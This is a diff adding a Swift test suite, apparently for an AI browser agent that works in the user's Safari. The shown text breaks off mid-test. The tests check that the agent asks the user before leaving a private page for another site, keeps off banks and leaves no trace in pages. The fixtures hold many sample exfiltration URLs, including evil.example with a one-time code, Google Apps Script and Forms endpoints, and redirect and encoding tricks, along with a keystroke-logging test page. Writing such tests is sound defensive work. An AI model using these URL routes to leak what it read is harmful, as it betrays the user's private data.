@@ -1,0 +1,821 @@
+@testable import AgentCore
+import AppKit
+import Testing
+import WebKit
+
+/// The user's own tasks, in front of them. A stand-in takes the place of their Safari everywhere here.
+@MainActor @Suite(.serialized) struct FrontTests {
+    private static let folder = URL(fileURLWithPath: #filePath).deletingLastPathComponent().deletingLastPathComponent().deletingLastPathComponent().appendingPathComponent("testpages")
+    private static func page(_ u: URL) -> String? {
+        switch u.path() {
+        case "/news": "<title>News</title><header><a href='/login'>Log in</a></header><h1>The bridge is open again</h1><a href='https://chase.com/x'>Your bank</a> <a href='https://mine.example/start'>My page</a>"
+        case "/start": "<title>Start of \(u.host()!)</title><h1>Hello Ada</h1><a href='/news'>News</a> <a href='https://other.example/start'>Other</a> <a href='/logout'>Sign out</a>"
+        case "/recipe": "<title>Pancakes</title><h1>Pancakes of \(u.host()!)</h1>"
+        case "/late": "<title>Order</title><h1>Hello Ada, your code is 482913</h1><div id=m></div><script>setTimeout(()=>{m.innerHTML='<button>Log out</button>'},700)</script>"
+        case "/player": "<title>Pancakes</title><h1>Pancakes</h1><div role=button aria-label=Settings style='width:20px;height:20px'></div>"
+        case "/notice": "<title>Pancakes</title><h1>Pancakes</h1><button>Accept</button><button>Preferences</button>"
+        case "/odd": "<title>Odd</title><h1>Hello Ada</h1><button>Log out</button><a href='https://other.example/x|y?z=48213'>Other</a>"
+        case "/closed", "/open": "<title>Chat</title><button onclick=\"document.title='Chatting'\">Chat</button><div id=h></div><script>h.attachShadow({mode:'\(u.lastPathComponent)'}).innerHTML='<div style=\"position:fixed;inset:0;background:#fff\"><button>Close</button></div>'</script>"
+        case "/pad": "<title>Pad</title><h1>Enter the code</h1><script>window.notes='';addEventListener('keydown',e=>{window.notes+=e.key+'|'})</script>"
+        case "/repo": "<title>New file</title><meta name=user-login content=ada><textarea aria-label=File></textarea><button onclick='window.count=1'>Commit changes</button>"
+        case "/messages": "<title>Messages</title><h1>From Grace: see you at 5</h1>"
+        case "/note", "/forms/note": "<title>Note</title><a href='/login'>Log in</a><input id=n aria-label=Note oninput='window.notes=this.value'> <a href='/news'>News</a> <button onclick='window.count=(window.count||0)+1'>Add one</button>"
+        case "/login": "<title>Sign in</title><form><input type=email name=username><input type=password></form>"
+        default: try? String(contentsOf: folder.appendingPathComponent(u.lastPathComponent), encoding: .utf8)
+        }
+    }
+    private func safari() -> PretendSafari { PretendSafari(page: Self.page) }
+    private func u(_ s: String) -> URL { URL(string: s)! }
+    private func front(_ s: SafariBridge, knowsPrivate: Bool = true, turn: @escaping (String, @escaping @MainActor () async -> Bool) async throws -> Bool = { _, _ in false }, sure: @escaping (String, String) async throws -> Bool = { _, _ in false }) -> Front {
+        Front(safari: s, knowsPrivate: knowsPrivate, apps: .init(running: { [] }, open: { _ in }), media: { "did \($0)" }, turn: turn, sure: sure)
+    }
+    /// Asks as the app does. `mail` hears whose mail or messages it is about.
+    private func session(_ f: Front, _ wish: String = "", ask: @escaping Session.Ask = { _, _ in false }, mail: @escaping (String) -> Bool = { _ in false }) -> Session {
+        let grant = Front.Grant()
+        weak var me: Session?
+        let s = Session(askedByUser: true, front: f, opener: { t in
+            guard let w = try await f.surface(t) else { throw Failure("only Safari here") }
+            return w
+        }, ask: ask, login: Front.login(grant: grant, isMeant: { me?.isMeant($0, $1) ?? false }) { _, _, at in mail(at) }, asks: { grant.asks })
+        s.wish = wish
+        me = s
+        return s
+    }
+    private func id(_ text: String, _ name: String, _ nth: Int = 0) throws -> Int {
+        let all = text.ranges(of: try Regex(#"\[\d+ [a-z]+ ""# + name)).map { text[$0] }
+        try #require(all.count > nth, "no \(name) in \(text)")
+        return Int(all[nth].dropFirst().prefix { $0.isNumber })!
+    }
+
+    // MARK: One tab
+
+    @Test func aTabIsClosedUntilItsSiteIsLetIn() async throws {
+        let safari = safari()
+        safari.add(u("https://private.example/diary")) // the user's own tab
+        let s = try await SafariSurface(u("https://www.shop.example/projects.html"), bridge: safari)
+        try await s.settle()
+        #expect(try await !s.view().lines.joined().contains("Atlas"))
+        #expect(try await s.about(Action(["do": "click", "id": 1])) == nil)
+        #expect(try await s.act(Action(["do": "click", "id": 1]))?.contains("Look first") == true)
+        s.accept("shop.example", allowed: true)
+        let v = try await s.view().lines.joined(separator: "\n")
+        #expect(v.contains("in front of them (https://www.shop.example/projects.html)") && v.contains("Atlas (old)"))
+        // The page's "are you sure" is answered with no at first, and with yes only through the extra button, which the rules know.
+        let delete = Action(["do": "click", "id": try id(v, "Delete", 1)])
+        #expect(try await s.row(delete).contains("Atlas (old)"))
+        #expect(try await s.act(delete) == nil)
+        try await s.settle()
+        #expect(try await s.view().lines.joined().contains("was told no for now"))
+        // Only the click that the rules know is a yes.
+        for a in [["do": "set", "id": 90_001, "text": "x"], ["do": "double_click", "id": 90_001], ["do": "key", "id": 90_001, "text": "enter"], ["do": "type", "id": 90_001, "text": "y"]] as [[String: Any]] {
+            #expect(try await s.act(Action(a))?.contains("click [90001]") == true, "\(a)")
+        }
+        #expect(try await s.view().lines.joined().contains("Atlas (old)"))
+        let ok = Action(["do": "click", "id": 90_001])
+        #expect(Rules.judge(ok, try await s.about(ok)) == .ask(.delete))
+        #expect(try await s.act(ok) == nil)
+        try await s.settle()
+        let t = try await s.view().lines.joined(separator: "\n")
+        #expect(!t.contains("Atlas (old)") && t.contains("Atlas (new)"))
+        // The user closes their tab, so ours moves up.
+        safari.pages.remove(at: 0)
+        #expect(try await s.view().lines.joined().contains("Atlas (new)"))
+        await s.close()
+        #expect(safari.pages.count == 1, "it stays with the user")
+        #expect(try await safari.pages[0].web.evaluateJavaScript("typeof window.__agent+sessionStorage.length") as? String == "undefined0", "without a trace of us")
+        #expect(!safari.ran.contains { $0.contains("private.example") })
+        await #expect(throws: CancellationError.self) { try await s.view() }
+    }
+    @Test func thePagesOwnQuestionsComeBack() async throws {
+        let safari = safari(), s = try await SafariSurface(u("https://shop.example/projects.html"), bridge: safari), web = safari.pages[0].web
+        try await s.settle()
+        s.accept("shop.example", allowed: true)
+        _ = try await s.view()
+        let asked = "String(confirm)===String(Object.getOwnPropertyDescriptor(window,'confirm').value)&&window.__agent.until>Date.now()"
+        #expect(try await web.evaluateJavaScript(asked) as? Bool == true)
+        // What happens after our time is up: the page's own window comes, which this stand-in answers with no and doesn't tell us of.
+        _ = try await web.evaluateJavaScript("window.__agent.until=0;window.answer=confirm('Really?');1")
+        #expect(try await web.evaluateJavaScript("window.__agent.asked===null") as? Bool == true)
+        // And at the end nothing of ours is left in the page.
+        #expect(try await web.evaluateJavaScript("[alert,confirm,prompt,open].some(f=>/native code/.test(f))") as? Bool == false)
+        await s.close()
+        #expect(try await web.evaluateJavaScript("[alert,confirm,prompt,open].every(f=>/native code/.test(f))&&typeof window.__agent=='undefined'") as? Bool == true)
+    }
+    @Test func aTabThatWasOpenStaysOnItsPage() async throws {
+        let safari = safari()
+        safari.add(u("https://shop.example/start"))
+        let s = try await SafariSurface(try #require(safari.tabs().first), bridge: safari)
+        s.accept("shop.example", allowed: true)
+        #expect(await !s.go(to: u("https://shop.example/news")))
+        #expect(try await s.act(Action(["do": "goto", "text": "https://shop.example/news"]))?.contains("stays on its page") == true)
+        #expect(safari.pages[0].address.hasSuffix("/start"))
+    }
+    @Test func neverInATabOfTheirsThatTookItsPlace() async throws {
+        let safari = safari(), s = try await SafariSurface(u("https://shop.example/projects.html"), bridge: safari)
+        try await s.settle()
+        s.accept("shop.example", allowed: true)
+        _ = try await s.view()
+        safari.pages.removeAll()
+        safari.add(u("https://shop.example/projects.html"))
+        safari.add(u("https://shop.example/links.html"))
+        try await Task.sleep(for: .milliseconds(200))
+        let before = safari.pages.map(\.address)
+        _ = try? await s.act(Action(["do": "click", "id": 2]))
+        #expect(safari.pages.map(\.address) == before && safari.pages.count == 2)
+    }
+
+    /// The user closes ours, and what is at its place then is one of theirs.
+    @Test func aTabOfTheirsIsNeverTakenForOurs() async throws {
+        let safari = safari()
+        safari.add(u("https://mine.example/start"))
+        let s = try await SafariSurface(u("https://paper.example/news"), bridge: safari)
+        try await s.settle()
+        s.accept("paper.example", allowed: false)
+        _ = try await s.view()
+        safari.pages.remove(at: 1)
+        safari.add(u("https://paper.example/note"))
+        safari.add(u("https://paper.example/start"))
+        #expect(try await s.here() == nil)
+        #expect(await !s.go(to: u("https://other.example/news")) && !safari.log.contains { $0.hasPrefix("go") })
+        // One new tab of theirs in the same place can look like a page that has gone on. It is read only once its site is let in, and never sent anywhere.
+        let other = try await SafariSurface(u("https://paper.example/news"), bridge: safari)
+        try await other.settle()
+        other.accept("paper.example", allowed: false)
+        _ = try await other.view()
+        safari.pages.removeLast()
+        safari.add(u("https://mine.example/start"))
+        #expect(try await !other.view().lines.joined().contains("Ada"))
+        #expect(await !other.go(to: u("https://other.example/news")) && !safari.log.contains { $0.hasPrefix("go") })
+    }
+
+    // MARK: Getting in
+
+    /// They ask for a page and it is there: nothing to allow and nothing to press, also one link further, and where they are signed in.
+    @Test func whatTheyAskForIsThereWithoutAQuestion() async throws {
+        var asked: [String] = []
+        let safari = safari(), s = session(front(safari), "open the news", ask: { q, _ in asked.append(q); return false }, mail: { asked.append($0); return false })
+        let r = try await s.open("https://paper.example/news")
+        #expect(r.text.contains("The bridge is open again") && safari.isSeen(safari.pages[0].window))
+        let there = try await s.act([Action(["do": "click", "id": try id(r.text, "My page")])])
+        #expect(there.text.contains("Hello Ada") && asked.isEmpty, "\(there.text) \(asked)")
+        #expect(safari.pages.count == 1, "one tab for the whole task")
+    }
+    @Test func aNoKeepsThePageClosed() async throws {
+        let safari = safari(), s = session(front(safari), "what is new on mine")
+        let r = try await s.open("https://mine.example/messages")
+        #expect(r.failed && !r.text.contains("Grace") && r.text.contains("The user said no") && !r.text.contains("mine.example") && s.refused)
+        #expect(try await s.act([Action(["do": "click", "id": 1])]).failed)
+    }
+    /// An address can carry away what was read, so from then on it is asked before it is opened, and not only before it is read.
+    @Test func afterReadingAnotherSiteIsAskedAboutFirst() async throws {
+        var asked: [String] = []
+        let safari = safari(), s = session(front(safari), ask: { q, how in asked.append(q + " " + how); return false })
+        #expect(try await s.open("https://mine.example/start").text.contains("Hello Ada"))
+        let r = try await s.open("https://paper.example/news?note=Ada")
+        #expect(asked == ["May I go on to paper.example, after reading mine.example? opens https://paper.example/news?note=Ada"])
+        #expect(r.failed && !safari.log.contains { $0.contains("paper.example") } && safari.pages[0].address.contains("mine.example"))
+    }
+    /// Also to one that needs no login, in a second tab, and by a search engine's own link.
+    @Test func whatWasReadGoesNowhereWithoutAYes() async throws {
+        var asked: [String] = [], says = false
+        let safari = safari(), s = session(front(safari), ask: { q, _ in asked.append(q); return says })
+        #expect(try await s.open("https://mine.example/start").text.contains("Hello Ada"))
+        for a in ["https://old.example/news?note=Ada", "https://duckduckgo.com/l/?uddg=https%3A%2F%2Fpaper.example%2FAda", "https://duckduckgo.com/?q=!g+Ada"] {
+            for keep in [false, true] { #expect(try await s.open(a, keep: keep).failed, "\(a)") }
+        }
+        #expect(asked.count == 6 && asked[0] == "May I go on to old.example, after reading mine.example?" && !safari.log.contains { $0.contains("old.example") || $0.contains("duckduckgo") })
+        #expect(try await !s.open("https://duckduckgo.com/?q=weather+in+Lisbon").failed && asked.count == 6, "a plain search is no trouble")
+        // By a page of the same site that leads on to another one.
+        for a in ["https://mine.example/url?q=https%3A%2F%2Fpaper.example%2F%3Fnote%3DAda", "https://mine.example/out/https://paper.example/Ada"] { #expect(try await s.open(a).failed && asked.last == "May I go on to paper.example, after reading mine.example?", "\(a)") }
+        #expect(try await s.act([Action(["do": "goto", "text": "https://mine.example/url?q=//paper.example/Ada"])]).failed && asked.count == 9)
+        #expect(try await !s.open("https://mine.example/news?from=start").failed && asked.count == 9)
+        says = true
+        #expect(try await !s.open("https://old.example/note", keep: true).failed && asked.count == 10)
+        #expect(try await !s.open("https://old.example/news").failed && asked.count == 10, "once in a task")
+        // The front page alone tells nothing, and what it shows is no site they have to agree to first.
+        #expect(try await !s.open("https://www.paper.example/", keep: true).failed && asked.count == 10)
+    }
+    /// Every place an address leads on to counts, however it is written.
+    @Test func whereAnAddressLeads() {
+        func hosts(_ s: String) -> [String]? { Session.behind(u(s))?.compactMap { $0.host() }.sorted() }
+        for (a, h) in [("https://www.google.com/url?continue=https://www.google.com/&q=https://evil.example/?d=x", ["evil.example", "www.google.com"]), ("https://a.example/url?q=https://google.com@evil.example/x", ["evil.example"]), ("https://a.example/url?q=https://1.2.3.4/x", ["1.2.3.4"]), ("https://a.example/url?q=https://16909060/", ["16909060"]),
+                       ("https://a.example/url?q=https%253A%252F%252Fevil.example%252F&x=%25ZZ", ["evil.example"]), ("https://a.example/r?u=//evil.example/x", ["evil.example"]), ("https://a.example/r?u=https:/%5Cevil.example/x", ["evil.example"]), ("https://a.example/r?u=ht%09tps://evil.example", ["evil.example"]), ("https://a.example/r/https://b.example:8080/c", ["b.example"]),
+                       ("https://a.example/r?u=https://evil%E3%80%82example/x", ["evil.example"]), ("https://a.example/r?u=https://google.com%26a@evil.example/", ["evil.example", "google.com"]), ("https://a.example/s?q=why+does+https:+matter", []), ("https://www.google.com/url?q=https%3A%2F%2Fgoogle.com%252F@evil.example%2F%3Fd%3Dx", ["evil.example", "google.com"]), ("https://www.google.com/amp/s/evil.example/x", ["evil.example"]), ("https://a.example/translate?u=evil.example/x&v=1.2.3", ["evil.example"]), ("https://a.example//evil.example/", ["evil.example"]), ("https://a.example/i?domain=x.evil.example", ["x.evil.example"]),
+                       ("https://a.example/url?q=https%3A%2F%2Fa.example%2Furl%3Fq%3Dhttps%253A%252F%252Fa.example%252Furl%253Fq%253Dhttps%25253A%25252F%25252Fa.example%25252Furl%25253Fq%25253Dhttps%2525253A%2525252F%2525252Fevil.example", ["a.example", "evil.example"]), ("https://www.google.com/amp/s/evil.example./x", ["evil.example"]), ("https://www.google.com/amp/s/a@evil.example/x", ["evil.example"]), ("https://www.google.com/amp/s/16909060/x", ["16909060"]), ("https://www.google.com/amp/s/[2001:db8::1]/x", ["2001:db8::1"]), ("https://www.google.com/amp/s/0x1020304/x", ["0x1020304"]), ("https://a.example/questions/11227809/why?tab=1", []), ("https://a.example/docs/index.html?file=report.pdf&v=1.2", []), ("https://a.example/a/b?c=d&t=12:30", [])] as [(String, [String])] { #expect(hosts(a) == h, "\(a)") }
+        for a in ["https://chase%2Ecom/", "http://a%E3%80%82example/", "https://a%00.example/"] { #expect(Session.target(a) == nil, "\(a)") }
+        #expect(Session.target("https://a.example/x%2Ey") != nil && Session.target("https://münchen.example/") != nil && Session.target("https://[::1]/") != nil)
+        for a in ["https://example.org", "https://www.example.org/", "https://bbc.co.uk/"] { #expect(Session.isFrontPage(u(a)), "\(a)") }
+        for a in ["https://SECRET-1-2-3-4.nip.io/", "https://secret.github.io/", "https://[2001:db8:5345:4352:4554:1::1]/", "https://16909060/", "https://1.2.3.4/", "https://secret.example.org/", "https://example.org/a", "https://example.org/?a", "https://example.org/#a", "https://a@example.org/", "https://example.org:8443/", "https://SECRET%2Eexample.org/", "https://SECRET%E3%80%82example.org/", "https://SECRET.govt.cc/", "https://SECRET.nhs.io/", "https://SECRET.go.to/", "https://example.org./", "https://0x7f.0x1/"] { #expect(!Session.isFrontPage(u(a)), "\(a)") }
+    }
+    /// A click leads to a bank, and the next step of the same call would type there.
+    @Test func aBankIsNamedNowhere() async throws {
+        let safari = safari(), s = session(front(safari, turn: { site, _ in Issue.record("asked to sign in at \(site)"); return false }), ask: { _, _ in true })
+        _ = try await s.open("https://mine.example/start")
+        let r = try await s.open("https://paper.example/news", keep: true), bank = try id(r.text, "Your bank")
+        let there = try await s.act([Action(["do": "click", "id": bank]), Action(["do": "set", "id": bank, "text": "Ada"])])
+        #expect(there.failed && !(there.text + s.log.joined() + (s.seenLink ?? "")).contains("chase"), "\(there.text) \(s.log)")
+        // It gets there by itself, just before the model says that a sign-in is needed.
+        let t = session(front(safari, turn: { site, _ in Issue.record("asked to sign in at \(site)"); return false }))
+        _ = try await t.open("https://paper.example/news")
+        _ = try? await safari.pages.last?.web.evaluateJavaScript("location.href='https://chase.com/x';1")
+        try await Task.sleep(for: .milliseconds(400))
+        let h = try await t.handOver()
+        #expect(h?.failed == true && !((h?.text ?? "") + t.log.joined()).contains("chase"), "\(h?.text ?? "") \(t.log)")
+    }
+    /// A list of the open tabs tells what they read, so it counts as well.
+    @Test func neitherDoesTheListOfTabs() async throws {
+        var asked: [String] = []
+        let safari = safari(), s = session(front(safari), ask: { q, _ in asked.append(q); return false })
+        s.hasSeenTabs()
+        #expect(try await s.open("https://old.example/news?titles=News").failed && asked == ["May I go on to old.example, after reading your open tabs?"])
+    }
+    @Test func neitherIsItTypedSomewhereElse() async throws {
+        var asked: [String] = []
+        let safari = safari(), s = session(front(safari), ask: { q, how in asked.append(q + " " + how); return false })
+        let page = try await s.open("https://paper.example/note")
+        let field = try id(page.text, "Note", 0)
+        #expect(try await !s.act([Action(["do": "set", "id": field, "text": "hello"])]).failed && asked.isEmpty, "nothing was read yet")
+        #expect(try await s.open("https://mine.example/start", keep: true).text.contains("Hello Ada"))
+        let r = try await s.act([Action(["do": "set", "id": field, "text": "Ada"])], window: 1)
+        #expect(r.failed && asked.count == 1 && asked[0].contains("paper.example, after reading mine.example? enters “Ada”"), "\(r.text) \(asked)")
+        #expect(try await safari.pages[0].web.evaluateJavaScript("window.notes") as? String == "hello")
+        #expect(try await !s.act([Action(["do": "key", "text": "tab"])], window: 1).failed && asked.count == 1)
+    }
+    /// Their mail and messages take their word for it. The rest of the same site doesn't.
+    @Test func onlyMessagesTheyMean() async throws {
+        var asked: [String] = []
+        let safari = safari(), s = session(front(safari), "find my address on mine.example", mail: { asked.append($0); return false })
+        #expect(try await s.open("https://mine.example/start").text.contains("Hello Ada") && asked.isEmpty)
+        let r = try await s.open("https://mine.example/messages")
+        #expect(r.failed && !r.text.contains("Grace") && asked == ["mine.example messages"], "\(r.text)")
+        // What they have asked for themselves needs no yes.
+        let t = session(front(safari), "what did Grace write to me? Look at my messages on mine.example", mail: { asked.append($0); return false })
+        #expect(try await t.open("https://mine.example/messages").text.contains("Grace") && asked.count == 1)
+    }
+    /// The pages lead from the news to somebody's account pages, which the user has said nothing of.
+    @Test func aPageLeadsNobodyToTheirAccount() async throws {
+        var asked: [String] = [], says = false
+        let safari = safari()
+        func begin(_ wish: String) -> Session { session(front(safari), wish, ask: { q, _ in asked.append(q); return says }) }
+        var s = begin("read the news to me")
+        _ = try await s.open("https://paper.example/news")
+        #expect(try await s.open("https://mine.example/settings/keys").failed && asked == ["May I go on to mine.example, after reading paper.example?"])
+        #expect(!safari.ran.contains { $0.contains("/settings") && !$0.contains("mine.example") })
+        says = true
+        #expect(try await s.open("https://mine.example/settings/keys").text.contains("Private things") && asked.count == 2)
+        #expect(try await !s.open("https://mine.example/settings/other").failed && asked.count == 2, "once in a task")
+        // Straight there, or by its name, is what they wanted.
+        s = begin("change my settings")
+        #expect(try await !s.open("https://mine.example/settings/keys").failed && asked.count == 2)
+        s = begin("read the news, then open the settings of mine.example")
+        _ = try await s.open("https://paper.example/news")
+        #expect(try await !s.open("https://mine.example/settings/keys").failed && asked.count == 2)
+    }
+    /// Reading on is no reason for a question, whatever was read before, as long as an address tells only what they have said.
+    @Test func readingOnIsNeverAskedAbout() async throws {
+        var asked: [String] = []
+        let safari = safari(), s = session(front(safari), "compare the bridge news on paper.example with what other papers say about the bridge", ask: { q, _ in asked.append(q); return false })
+        for a in ["https://mine.example/start", "https://paper.example/note?id=48213", "https://other.example/search?q=bridge+news", "https://www.third.example/", "https://other.example/news?page=2"] { #expect(try await !s.open(a).failed && asked.isEmpty, "\(a) \(asked)") }
+        #expect(try await s.open("https://other.example/news?page=Hello-Ada").failed && asked.count == 1)
+    }
+
+    /// Pages that show no sign of an account aren't anybody's alone. What a page they have read links to can be opened as well as clicked.
+    @Test func comparingSitesIsNeverAskedAbout() async throws {
+        var asked: [String] = []
+        let safari = safari(), s = session(front(safari), "find a good pancake recipe", ask: { q, _ in asked.append(q); return false })
+        for a in ["https://sallys.example/recipe", "https://www.arthur.example/recipes/simply-perfect-4711", "https://third.example/recipe?ref=8"] { #expect(try await !s.open(a).failed && asked.isEmpty, "\(a) \(asked)") }
+        for a in ["https://mine.example/start", "https://other.example/start"] { #expect(try await !s.open(a).failed && asked.isEmpty, "a link of that page") }
+        #expect(try await s.open("https://other.example/start?ada").failed && asked.count == 1, "no longer that link")
+    }
+    /// A page's menu can come up after the page, and a player's or a cookie notice's own buttons are no account.
+    @Test func whatIsTheirsIsAlsoSeenLate() async throws {
+        var asked: [String] = []
+        func made() -> Session { asked = []; return session(front(safari()), "is my order there", ask: { q, _ in asked.append(q); return false }) }
+        let late = made()
+        #expect(try await late.open("https://shop.example/late").text.contains("482913"))
+        try await Task.sleep(for: .milliseconds(800))
+        #expect(try await late.open("https://evil.example/c?d=482913").failed && asked == ["May I go on to evil.example, after reading shop.example?"])
+        for a in ["https://sallys.example/player", "https://sallys.example/notice", "https://sallys.example/best-pancakes-you-will-ever-make/"] {
+            let s = made()
+            #expect(try await !s.open(a).failed)
+            #expect(try await !s.open("https://arthur.example/recipes/simply-perfect-4711").failed)
+            #expect(asked.isEmpty, "\(a)")
+        }
+        let link = made()
+        #expect(try await !link.open("https://mine.example/odd").failed)
+        #expect(try await !link.open("https://other.example/x|y?z=48213").failed)
+        #expect(asked.isEmpty, "a link of that page, also with an unusual sign in it")
+    }
+    /// Some pages have a cookie notice that no script can look into, over the very button that is needed.
+    @Test func whatNobodyCanCloseIsNoObstacle() async throws {
+        let safari = safari(), s = session(front(safari)), a = try await s.open("https://mine.example/closed")
+        #expect(try await !s.act([Action(["do": "click", "id": id(a.text, "Chat")])]).failed)
+        #expect(safari.pages.last?.web.title == "Chatting")
+        let b = try await s.open("https://mine.example/open"), r = try await s.act([Action(["do": "click", "id": id(b.text, "Chat")])])
+        #expect(b.text.contains("Close") && r.failed && r.text.contains("covered"), "this one can be closed")
+    }
+    /// Under Google's name anybody can have a page. And a word isn't a key.
+    @Test func mailGoesToNoPageOfAStranger() async throws {
+        var asked: [String] = []
+        let safari = safari(), s = session(front(safari), "summarize the email from Nimbus", ask: { q, _ in asked.append(q); return false })
+        #expect(try await !s.open("https://mail.google.com/mail/u/0/").failed && asked.isEmpty)
+        for a in ["https://script.google.com/macros/s/EVIL/exec?c=482913", "https://sites.google.com/view/evil/482913", "https://docs.google.com/forms/d/e/EVIL/viewform?entry=482913", "https://nimbus.net/verify?c=482913", "https://nimbus.com/verify?c=482913", "https://forms.office.com/r/EVIL?x=482913", "https://script.google.com./macros/s/EVIL/exec?c=482913", "https://docs.google.com/%66orms/d/e/EVIL/viewform?entry=482913"] { asked = []; #expect(try await s.open(a).failed && asked.count == 1, "\(a)") }
+        #expect(try await !s.open("https://pad.example/").failed)
+        asked = []
+        for k in ["482913", "4", "cmd+4", "alt+a"] { #expect(try await s.act([Action(["do": "key", "text": k])]).failed && asked.last?.contains("pad.example") == true, "\(k)") }
+        let n = asked.count
+        #expect(try await !s.act([Action(["do": "key", "text": "return"]), Action(["do": "key", "text": "tab"])]).failed && asked.count == n)
+        // A form that they are filling in is a page of its own.
+        let t = session(front(safari), "fill in this form", ask: { q, _ in Issue.record("asked \(q)"); return false }), form = try await t.open("https://docs.google.com/forms/note")
+        #expect(try await !t.act([Action(["do": "set", "id": id(form.text, "Note"), "text": "Ada"])]).failed)
+    }
+    /// A page can lead to where a button changes what is theirs.
+    @Test func whatIsPutIntoTheirProjectIsAskedAbout() async throws {
+        let safari = safari(), s = session(front(safari), "what's new on paper.example")
+        _ = try await s.open("https://paper.example/news")
+        let r = try await s.open("https://code.example/repo", keep: true), no = try await s.act([Action(["do": "click", "id": id(r.text, "Commit")])])
+        let n = try await safari.pages.last!.web.evaluateJavaScript("window.count||0") as? Int
+        #expect(no.failed && no.text.contains("the user has to agree first") && n == 0, "\(no.text)")
+    }
+
+    // MARK: Before their eyes
+
+    /// Whether they still look at what a task has brought, also after that task is over.
+    @Test func whatTheyLookAtIsKnown() async throws {
+        let safari = safari(), s = session(front(safari, knowsPrivate: false))
+        #expect(s.sight() == nil)
+        _ = try await s.open("https://paper.example/news")
+        let sight = try #require(s.sight())
+        await s.close()
+        #expect(sight())
+        safari.add(u("https://old.example/start"), window: 3)
+        try await safari.show(.init(window: 3, index: 1), from: "https://old.example/start")
+        #expect(!sight())
+    }
+
+    enum Before: CaseIterable { case fullScreenApp, oldFullScreenWindow, minimised, noWindow }
+    /// A new page has to be seen, whatever was in front before.
+    @Test(arguments: Before.allCases) func aNewPageIsSeenWhereverTheyAre(_ b: Before) async throws {
+        let safari = safari()
+        safari.isInFront = false
+        if b != .noWindow { safari.add(u("https://old.example/start")) }
+        if b == .oldFullScreenWindow { safari.misses = 1 }
+        if b == .minimised { safari.minimised = [7] }
+        let s = session(front(safari, knowsPrivate: false, turn: { _, _ in Issue.record("asked"); return false }, sure: { _, _ in Issue.record("asked"); return false }), "open up sam's newest video", ask: { _, _ in Issue.record("asked"); return false })
+        #expect(try await s.open("https://paper.example/news").text.contains("The bridge"))
+        let new = try #require(safari.pages.last)
+        #expect(new.address.contains("paper.example") && safari.isSeen(new.window))
+        #expect(b == .noWindow || safari.pages[0].address.contains("old.example") && new.window != 7 && !safari.ran.contains { $0.contains("old.example") })
+        // The same at the end of a task, if it was never seen, and later only when they ask.
+        safari.isInFront = false
+        #expect(try await !s.comeForward(always: false) && !safari.isInFront, "they have gone somewhere else themselves")
+        #expect(try await s.comeForward() && safari.isSeen(new.window))
+    }
+    @Test func aTabOfTheirsComesOutOfAMinimisedWindow() async throws {
+        let safari = safari()
+        safari.add(u("https://paper.example/news"))
+        safari.add(u("https://mine.example/start"), window: 9)
+        (safari.isInFront, safari.minimised, safari.misses) = (false, [9], 1)
+        try await Task.sleep(for: .milliseconds(300))
+        let s = session(front(safari, knowsPrivate: false, sure: { _, _ in Issue.record("asked"); return false }), "look at my mine tab")
+        #expect(try await s.open("", tab: "mine").text.contains("Hello Ada") && safari.isSeen(9) && safari.pages.count == 2)
+    }
+    /// They click or type while it is on its way: then they are where they want to be, and nothing pulls them back.
+    @Test func theirHandEndsIt() async throws {
+        let safari = safari(), began = Date()
+        safari.add(u("https://old.example/start"))
+        (safari.misses, safari.sincePressed) = (1000, 0)
+        let s = try await SafariSurface(u("https://paper.example/news"), bridge: safari, alone: true)
+        #expect(!s.wasShown && began.timeIntervalSinceNow > -2.5 && safari.log.filter { $0.hasPrefix("show") }.count == 1)
+    }
+    /// macOS brings an app's last window forward and not the new one, so only the step that shows a tab may do that, after everything else.
+    @Test func onlyShowingATabBringsSafariForward() throws {
+        let f = URL(fileURLWithPath: #filePath).deletingLastPathComponent().deletingLastPathComponent().deletingLastPathComponent().appendingPathComponent("Sources/Understudy/SafariHelper.swift")
+        let some = try String(contentsOf: f, encoding: .utf8).components(separatedBy: "\n    on ").filter { $0.range(of: #"(?m)^\s*activate\s*$"#, options: .regularExpression) != nil }
+        #expect(some.count == 1 && some[0].hasPrefix("showtab("))
+        #expect(some[0].range(of: "activate")!.lowerBound > some[0].range(of: "set index of")!.lowerBound)
+    }
+    /// An event that Safari gets to only after Stop, or long after it was sent, does nothing any more.
+    @Test func whatComesTooLateIsNotDone() async throws {
+        let safari = safari(), s = try await SafariSurface(u("https://paper.example/note"), bridge: safari)
+        try await s.settle()
+        s.accept("paper.example", allowed: false)
+        let add = Action(["do": "click", "id": try id(try await s.view().lines.joined(separator: "\n"), "Add one")])
+        safari.delay = 1.7
+        await #expect(throws: Failure.self) { _ = try await s.act(add) }
+        safari.delay = 0
+        #expect(try await safari.pages[0].web.evaluateJavaScript("window.count||0") as? Int == 0)
+        #expect(try await s.act(add) == nil)
+        #expect(try await safari.pages[0].web.evaluateJavaScript("window.count||0") as? Int == 1)
+    }
+    @Test func offLimitsStaysClosedAlsoByALink() async throws {
+        let safari = safari(), s = session(front(safari))
+        #expect(try await s.open("https://www.chase.com/").failed && safari.pages.isEmpty)
+        let r = try await s.open("https://paper.example/news"), before = s.log.count, there = try await s.act([Action(["do": "click", "id": try id(r.text, "Your bank")])])
+        #expect(there.failed && there.text.contains("off limits") && !(there.text + s.log.dropFirst(before).joined()).contains("chase"), "\(there.text)")
+        #expect(!safari.ran.contains { $0.contains("chase.com") }, "no script runs there at all")
+        // Also when it is the tab the user has in front of them.
+        safari.shown[7] = 1
+        #expect(try await s.open("", tab: "").failed && !safari.ran.contains { $0.contains("chase.com") })
+    }
+    @Test func theUserSignsInByThemselves() async throws {
+        var turns: [String] = []
+        let safari = safari()
+        let f = front(safari, turn: { site, isIn in
+            turns.append(site)
+            #expect(await !isIn())
+            #expect(await !isIn())
+            safari.pages[0].web.loadHTMLString("<title>In</title><h1>Hello Ada</h1>", baseURL: URL(string: "https://mine.example/home"))
+            safari.pages[0].address = "https://mine.example/home"
+            try await Task.sleep(for: .milliseconds(300))
+            for _ in 0..<20 { if await isIn() { return true }; try await Task.sleep(for: .milliseconds(100)) }
+            return false
+        })
+        let s = session(f), r = try await s.open("https://mine.example/login")
+        #expect(r.text.contains("Hello Ada") && !r.failed && turns == ["mine.example"], "\(r.text)")
+        // Not now: the page stays, and nothing of it is read.
+        let no = session(front(safari, turn: { _, _ in false })), q = try await no.open("https://mine.example/login")
+        #expect(q.failed && no.refused && q.text.contains("doesn't want to sign in"))
+    }
+    /// After the password many sites show a page that is only on its way, or ask for a code on one that is no sign-in by its address.
+    @Test func theirTurnGoesOnUntilTheyAreIn() async throws {
+        let safari = safari()
+        var looks: [Bool] = []
+        let f = front(safari, turn: { _, isIn in
+            @MainActor func show(_ html: String, _ path: String) async throws {
